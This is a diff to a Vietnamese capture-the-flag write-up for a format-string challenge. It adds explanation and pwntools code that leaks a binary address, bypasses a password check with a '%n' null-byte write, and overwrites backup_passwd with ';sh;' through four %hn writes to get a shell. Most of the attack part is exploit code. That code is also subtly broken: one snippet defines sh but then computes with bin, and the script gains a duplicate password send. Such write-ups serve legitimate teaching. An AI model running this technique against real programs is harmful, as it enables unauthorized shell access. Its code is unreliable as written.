@@ -20,10 +20,50 @@ Chương trình cho phép nhập vào biến name và passwd. Sau đó passwd đ
 
 ## Khai thác
 
+Xem gdb tại lệnh`printf` để xem các dữ liệu khai thác được:
+
 <img width="1172" height="617" alt="image" src="https://github.com/user-attachments/assets/222d10ee-ec45-4986-80e0-88a7ba9c1e38" />
 
+Trong Stack có biến secret chứa địa chỉ backup_passwd.
 
+- Leak binary: '%7$p' để in ra địa chỉ 
+- Bypass kiểm tra passwd: '%7$n' ghi đè NULL BYTE vào backup_passwd. Khi chương trình gọi `strncmp` thì so sánh 0 BYTE (passwd nhập gì cũng pass).
 
+Format string lần 1 :
+
+    payload=f'%7$n%7$p'.encode()
+    p.sendafter(b'Account:',payload)
+    p.recvuntil(b'Account: ')
+    exe_leak=int(p.recvline(),16)
+    exe.address=exe_leak-exe.sym['backup_passwd']
+    print(hex(exe_leak))
+
+Khi đã vào được hàm `write_passwd` thì lấy địa chỉ backup_passwd rồi ghi đè chuỗi `";sh;"` tạo shell.
+
+Format string lần 2 :
+
+    backup_passwd=exe.sym['backup_passwd']
+    sh=u64(b'";sh;"aa')
+
+    data={            
+        (bin>>0)&0xffff:backup_passwd,
+        (bin>>16)&0xffff:backup_passwd+2,
+        (bin>>32)&0xffff:backup_passwd+4,
+        (bin>>48)&0xffff:backup_passwd+6,
+    }    
+    order=sorted(data)
+    
+    payload=f'%{order[0]}c%42$hn'.encode()
+    payload+=f'%{order[1]-order[0]}c%43$hn'.encode()
+    payload+=f'%{order[2]-order[1]}c%44$hn'.encode()
+    payload+=f'%{order[3]-order[2]}c%45$hn'.encode()
+    payload=payload.ljust(64,b'A')
+    payload+=p64(data[order[0]])
+    payload+=p64(data[order[1]])
+    payload+=p64(data[order[2]])
+    payload+=p64(data[order[3]])
+    
+    p.sendlineafter(b'Password:',payload)
 
 # Script python
 
@@ -43,15 +83,15 @@ Chương trình cho phép nhập vào biến name và passwd. Sau đó passwd đ
     exe.address=exe_leak-exe.sym['backup_passwd']
     
     backup_passwd=exe.sym['backup_passwd']
-    bin=u64(b'";sh;"aa')
+    sh=u64(b'";sh;"aa')
+    
     data={
-        (bin>>0)&0xffff:backup_passwd,
-        (bin>>16)&0xffff:backup_passwd+2,
-        (bin>>32)&0xffff:backup_passwd+4,
-        (bin>>48)&0xffff:backup_passwd+6,
+        (sh>>0)&0xffff:backup_passwd,
+        (sh>>16)&0xffff:backup_passwd+2,
+        (sh>>32)&0xffff:backup_passwd+4,
+        (sh>>48)&0xffff:backup_passwd+6,
     }
     order=sorted(data)
-    
     payload=f'%{order[0]}c%42$hn'.encode()
     payload+=f'%{order[1]-order[0]}c%43$hn'.encode()
     payload+=f'%{order[2]-order[1]}c%44$hn'.encode()
@@ -61,6 +101,7 @@ Chương trình cho phép nhập vào biến name và passwd. Sau đó passwd đ
     payload+=p64(data[order[1]])
     payload+=p64(data[order[2]])
     payload+=p64(data[order[3]])
+    p.sendlineafter(b'Password:',payload)
     
     p.sendlineafter(b'Password:',payload)
     
